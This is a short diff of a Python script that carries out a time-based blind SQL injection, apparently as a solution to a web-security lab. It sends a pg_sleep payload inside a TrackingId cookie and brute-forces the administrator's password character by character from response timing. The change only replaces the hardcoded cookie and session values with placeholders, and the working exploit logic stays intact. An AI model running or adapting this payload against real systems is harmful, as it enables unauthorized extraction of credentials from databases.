@@ -13,7 +13,7 @@ def sqli_password(url):
         for j in range(32, 126):
             sqli_payload = "' || (select case when (username='administrator' and ascii(substring(password, %s, 1))='%s') then pg_sleep(10) else pg_sleep(-1) end from users) --" % (i, j)
             sqli_payload_encoded = urllib.parse.quote(sqli_payload)
-            cookie = {'TrackingId' : 'Rp7OQIc9LHgqB2yN' + sqli_payload_encoded, 'session' : 'vbnWNteFgLxOjJLrI441BOvoanJoubie'}
+            cookie = {'TrackingId' : 'your-tracking-id' + sqli_payload_encoded, 'session' : 'your-session-id'}
             r = requests.get(url, cookies=cookie, verify=False, proxies=proxies)
             if int(r.elapsed.total_seconds()) > 9:
                 password_extracted += chr(j)
